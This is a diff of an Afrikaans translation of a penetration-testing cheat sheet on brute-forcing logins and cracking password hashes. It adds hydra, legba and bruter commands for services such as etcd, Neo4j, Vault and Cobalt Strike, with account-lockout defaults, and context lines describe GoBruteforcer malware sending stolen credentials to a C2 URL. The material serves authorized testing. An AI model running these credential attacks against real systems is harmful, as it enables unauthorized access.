@@ -82,7 +82,7 @@ Finished in 0.920s.
 
 ### [pydictor](https://github.com/LandGrey/pydictor)
 
-### <span class="translation-source-anchor" id="wordlists"></span>Woordelyste
+### <span class="translation-source-anchor" id="wordlists"></span>Woordlyste
 
 - [**https://github.com/danielmiessler/SecLists**](https://github.com/danielmiessler/SecLists)
 - [**https://github.com/Dormidera/WordList-Compendium**](https://github.com/Dormidera/WordList-Compendium)
@@ -104,6 +104,19 @@ Die volgende gedrag is in GoBruteforcer-wanware se skandeerwerkvloei waargeneem;
 - **Toets die dienspoort** met ’n kort uitteltyd (~2s) voordat jy **aanmeldings in gewone teks** probeer (FTP/21, MySQL/3306, Postgres/5432, phpMyAdmin oor HTTP/80), en gebruik ’n **klein ingeboude lys met aanmeldbewyse** as die afhaal van aanmeldbewyse vanaf C2 misluk.
 - **Eksfiltreer treffers** met klein HTTP GET-seinboodskappe soos `http://<c2>:9090/pst?i=<ip>&c=<svc_code>&u=<user>&p=<pass>&e=<extra>` (dienskodes soos `1=PMA`, `2=MySQL`, `3=FTP`, `4=Postgres`), terwyl ’n algemene blaaier-User-Agent hergebruik word om in te meng.
 - **’n phpMyAdmin-sprei-aanval** kan ongeveer 80 waarskynlike paaie met `GET /index.php?lang=en` brute-force, PMA-merkers (`pmahomme`-tema/`phpmyadmin.css`/`navigation.php`) opspoor en `codemirror.css?v=X.Y.Z` ontleed om die verifikasiemetode te bepaal: weergawes `<4.9` aanvaar GET-parameters `pma_username`/`pma_password`; weergawes `>=4.9` gebruik POST met `server=1`, CSRF-`token` en dieselfde aanmeldbewyse.
+
+## <span class="translation-source-anchor" id="brute-force-from-scan-files"></span>Brute Force vanaf skanlêers
+
+Om elke diens wat deur ’n poortskandering gevind is te toets, eerder as om een hulpmiddel per diens te begin, lees [BruteSpray](https://github.com/x90skysn3k/brutespray) en [bruter](https://github.com/vflame6/bruter) Nmap (GNMAP/XML), Nessus, en Nexpose-uitvoer en kies die module vir elke ontdekte diens.<sup>[[18]](#references)[[19]](#references)</sup>
+
+```bash
+nmap -sV -oA scan 10.0.0.0/24 # writes scan.nmap, scan.gnmap and scan.xml
+
+brutespray -f scan.gnmap -u admin -p passwords.txt
+
+# Unauthenticated-access checks and vendor default credentials, then the built-in default wordlists
+bruter all -n scan.xml --defaults --vulns
+```
 
 ## <span class="translation-source-anchor" id="services"></span>Dienste
 
@@ -146,7 +159,15 @@ legba scylla --username cassandra --password wordlists/passwords.txt --target lo
 [bruter](https://github.com/vflame6/bruter)
 
 ```bash
-bruter clickhouse -u default -p passwords.txt localhost:9000
+bruter clickhouse -t localhost:9000 -u default -p passwords.txt
+```
+
+### <span class="translation-source-anchor" id="cobalt-strike-team-server"></span>Cobalt Strike-spanbediener
+
+Operateurs koppel aan ’n spanbediener met een gedeelde wagwoord, dus is daar geen gebruikersname om te raai nie: net wagwoorde word probeer.<sup>[[19]](#references)[[20]](#references)</sup>
+
+```bash
+bruter cobaltstrike -t <IP>:50050 -p passwords.txt
 ```
 
 ### CouchDB
@@ -156,7 +177,7 @@ msf> use auxiliary/scanner/couchdb/couchdb_login
 hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst localhost -s 5984 http-get /
 ```
 
-### Docker Registry
+### <span class="translation-source-anchor" id="docker-registry"></span>Docker-register
 
 ```
 hydra -L /usr/share/brutex/wordlists/simple-users.txt  -P /usr/share/brutex/wordlists/password.lst 10.10.10.10 -s 5000 https-get /v2/
@@ -166,6 +187,12 @@ hydra -L /usr/share/brutex/wordlists/simple-users.txt  -P /usr/share/brutex/word
 
 ```
 hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst localhost -s 9200 http-get /
+```
+
+### etcd
+
+```bash
+bruter etcd -t <IP>:2379 -u root -p passwords.txt
 ```
 
 ### FTP
@@ -220,6 +247,15 @@ hydra -l USERNAME -P /path/to/passwords.txt -f <IP> imap -V
 hydra -S -v -l USERNAME -P /path/to/passwords.txt -s 993 -f <IP> imap -V
 nmap -sV --script imap-brute -p <PORT> <IP>
 legba imap --username user --password data/passwords.txt --target localhost:993
+```
+
+### InfluxDB
+
+Vir ongeverifieerde toegang en die tokengebaseerde 2.x-API, sien [Pentesting InfluxDB (8086/TCP)](../network-services-pentesting/8086-pentesting-influxdb.md).
+
+```bash
+# InfluxDB 1.x HTTP API (Basic authentication)
+bruter influxdb -t <IP>:8086 -u admin -p passwords.txt
 ```
 
 ### IRC
@@ -317,6 +353,14 @@ medusa -h <IP/Host> -u <username> -P <password_list> <-f | to stop medusa on fir
 
 #Legba
 legba mysql --username root --password wordlists/passwords.txt --target localhost:3306
+```
+
+### Neo4j
+
+Neo4j sluit ’n rekening by verstek vir 5 sekondes nadat 3 aanmeldpogings misluk het, en ’n geslote rekening word selfs met die korrekte wagwoord geweier, dus kan onbeperkte raaiwerk die geldige wagwoord mis.<sup>[[21]](#references)</sup>
+
+```bash
+bruter neo4j -t <IP>:7687 -u neo4j -p passwords.txt
 ```
 
 ### OracleSQL
@@ -474,7 +518,7 @@ legba smb --target share.company.com --username admin --password data/passwords.
 ### SMPP
 
 ```bash
-bruter smpp -u smppclient1 -p passwords.txt localhost:2775
+bruter smpp -t localhost:2775 -u smppclient1 -p passwords.txt
 ```
 
 ### SMTP
@@ -546,6 +590,15 @@ legba telnet \
     --single-match # this option will stop the program when the first valid pair of credentials will be found, can be used with any plugin
 ```
 
+### Vault (HashiCorp)
+
+Gebruikersuitsluiting in Vault is by verstek geaktiveer vir die `userpass`-, `ldap`- en `approle`-stawingsmetodes: 5 mislukte aanmeldings sluit die gebruiker vir 15 minute uit, en ’n uitgeslote gebruiker kan nie aanmeld voordat die uitsluiting verval nie.<sup>[[22]](#references)</sup>
+
+```bash
+# userpass auth method at its default mount
+bruter vault -t <IP>:8200 -u users.txt -p passwords.txt
+```
+
 ### VNC
 
 ```bash
@@ -577,11 +630,11 @@ crackmapexec winrm <IP> -d <Domain Name> -u usernames.txt -p passwords.txt
 - [~~http://hashtoolkit.com/reverse-hash?~~](http://hashtoolkit.com/reverse-hash?) (MD5 en SHA1)
 - [https://shuck.sh/get-shucking.php](https://shuck.sh/get-shucking.php) (MSCHAPv2/PPTP-VPN/NetNTLMv1 met/sonder ESS/SSP en met enige uitdaging se waarde)
 - [https://www.onlinehashcrack.com/](https://www.onlinehashcrack.com) (Hashes, WPA2-opnames en argiewe: MSOffice, ZIP, PDF...)
-- [https://crackstation.net/](https://crackstation.net) (Hashes)
+- [https://crackstation.net/](https://crackstation.net) (Hutsmerke)
 - [https://md5decrypt.net/](https://md5decrypt.net) (MD5)
 - [https://gpuhash.me/](https://gpuhash.me) (Hashes en lêerhashes)
-- [https://hashes.org/search.php](https://hashes.org/search.php) (Hashes)
-- [https://www.cmd5.org/](https://www.cmd5.org) (Hashes)
+- [https://hashes.org/search.php](https://hashes.org/search.php) (Hutsmerke)
+- [https://www.cmd5.org/](https://www.cmd5.org) (Hutsmerke)
 - [https://hashkiller.co.uk/Cracker](https://hashkiller.co.uk/Cracker) (MD5, NTLM, SHA1, MySQL5, SHA256, SHA512)
 - [https://www.md5online.org/md5-decrypt.html](https://www.md5online.org/md5-decrypt.html) (MD5)
 - [http://reverse-hash-lookup.online-domain-tools.com/](http://reverse-hash-lookup.online-domain-tools.com)
@@ -778,7 +831,7 @@ hash-identifier
 - **Rockyou**
 - [**Probable-Wordlists**](https://github.com/berzerk0/Probable-Wordlists)
 - [**Kaonashi**](https://github.com/kaonashi-passwords/Kaonashi/tree/master/wordlists)
-- [**Seclists - Passwords**](https://github.com/danielmiessler/SecLists/tree/master/Passwords)
+- [**Seclists - Wagwoorde**](https://github.com/danielmiessler/SecLists/tree/master/Passwords)
 
 ### <span class="translation-source-anchor" id="wordlist-generation-tools"></span>**Gereedskap vir woordlysgenerering**
 
@@ -1039,5 +1092,10 @@ Kraak van algemene toepassingshashes
 - [14] [Wat is nuut in hate_crack sedert 2.0](https://trustedsec.com/blog/whats-new-in-hate-crack-since-2-0)
 - [15] [hate_crack LLM-bestemmingsbeleid](https://github.com/trustedsec/hate_crack/blob/main/hate_crack/llm.py)
 - [16] [bkcrack-gebruik](https://github.com/kimci86/bkcrack/blob/master/readme.md)
-- [17] [bkcrack-tutoriaal oor bekende gewone teks](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
+- [17] [bkcrack-tutoriaal met bekende teks](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
+- [18] [BruteSpray-bewaarplek en gebruik](https://github.com/x90skysn3k/brutespray)
+- [19] [bruter-bewaarplek en gebruik](https://github.com/vflame6/bruter)
+- [20] [Cobalt Strike-gebruikersgids: Begin die Team Server](https://hstechdocs.helpsystems.com/manuals/cobaltstrike/current/userguide/content/topics/welcome_starting-cs-team-server.htm)
+- [21] [Neo4j-konfigurasie-instellings: `dbms.security.auth_max_failed_attempts` en `dbms.security.auth_lock_time`](https://neo4j.com/docs/operations-manual/current/configuration/configuration-settings/#config_dbms.security.auth_max_failed_attempts)
+- [22] [Vault-gebruikersuitsluiting](https://developer.hashicorp.com/vault/docs/concepts/user-lockout)
 {{#include ../banners/hacktricks-training.md}}
